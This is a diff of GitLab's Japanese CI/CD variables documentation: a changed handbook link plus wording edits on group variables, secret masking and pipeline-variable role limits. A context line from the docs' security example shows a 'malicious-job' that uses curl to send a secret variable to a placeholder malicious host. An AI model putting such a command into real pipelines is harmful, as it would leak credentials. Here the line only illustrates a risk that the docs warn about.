@@ -1,7 +1,7 @@
 ---
 stage: Verify
 group: Pipeline Authoring
-info: To determine the technical writer assigned to the Stage/Group associated with this page, see <https://handbook.gitlab.com/handbook/product/ux/technical-writing/#assignments>
+info: To determine the technical writer assigned to the Stage/Group associated with this page, see <https://handbook.gitlab.com/handbook/marketing/product-and-technical-marketing/technical-writing/#assignments>
 title: CI/CD変数
 description: 設定、使用方法、セキュリティ。
 ---
@@ -161,7 +161,7 @@ CI/CD変数をプロジェクトの設定に追加できます。プロジェク
    - **表示レベル**: **表示**、**マスクする** (デフォルト)、**マスクして非表示**を選択します。
    - **変数参照を展開**: オプション。選択した場合、変数は別の変数を参照できます。**表示レベル**が**マスクする**または**マスクして非表示**に設定されている場合、別の変数を参照することはできません。
 
-プロジェクトで利用可能なグループ変数は、プロジェクトの**設定** > **CI/CD** > **変数**セクションに表示されます。サブグループの変数は再帰的に継承されます。
+プロジェクトで利用可能なグループ変数は、プロジェクトの**設定** > **CI/CD** > **変数**セクションに表示されます。サブグループからの変数は、再帰的に継承されます。
 
 あるいは、グループ変数は[APIを使用して](../../api/group_level_variables.md)追加できます。
 
@@ -242,7 +242,7 @@ malicious-job:
     - curl --request POST --data "secret_variable=$SECRET_VARIABLE" "https://maliciouswebsite.abcd/"
 ```
 
-`accidental-leak-job`のようなスクリプトを通じてシークレットが意図せず漏洩するリスクを軽減するために、機密情報を含むすべての変数は常にジョブログでマスクされるべきです。[変数を保護ブランチと保護タグのみに制限](#protect-a-cicd-variable)することもできます。
+`accidental-leak-job`のようなスクリプトを介してシークレットが誤って漏洩するリスクを軽減するために、機密情報を含むすべての変数は、常にジョブログでマスクする必要があります。[変数を保護ブランチと保護タグのみに制限](#protect-a-cicd-variable)することもできます。
 
 あるいは、[外部のシークレット管理プロバイダーと接続](../secrets/_index.md)して、シークレットを保存および取得します。
 
@@ -472,7 +472,7 @@ job1:
 
 {{< /history >}}
 
-パイプライン変数を使用してパイプラインを実行できるユーザーを、特定のユーザーロールに制限できます。より低いロールのユーザーがパイプライン変数を使用しようとすると、`Insufficient permissions to set pipeline variables`（パイプライン変数を設定する権限がありません）というエラーメッセージが表示されます。
+パイプライン変数を使用したパイプラインの実行を、特定のユーザーロールを持つユーザーに制限できます。より低いロールのユーザーがパイプライン変数を使用しようとすると、`Insufficient permissions to set pipeline variables`（パイプライン変数を設定する権限がありません）というエラーメッセージが表示されます。
 
 前提条件: 
 
